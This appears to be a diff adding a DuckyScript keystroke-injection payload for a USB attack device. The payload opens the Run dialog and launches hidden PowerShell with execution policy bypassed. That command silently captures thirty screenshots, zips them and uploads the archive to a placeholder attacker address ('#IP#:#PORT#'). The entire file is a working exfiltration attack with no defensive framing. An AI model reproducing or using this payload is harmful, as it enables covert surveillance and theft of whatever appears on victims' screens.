@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;$o=$env:TEMP+'\cl';if(Test-Path $o){rm $o -Recurse -Force};mkdir
+STRING  $o|Out-Null;for($i=1;$i -le
+STRING  30;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap
+STRING  $b.Width,$b.Height;$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen(0,0,0,0,$b.Size);$
+STRING bmp.Save($o+'\'+$i+'.jpg');$bmp.Dispose();Start-Sleep
+STRING  10};Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\cl.zip')
+STRING  -Force;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\cl.zip')|Out-Null"
+ENTER
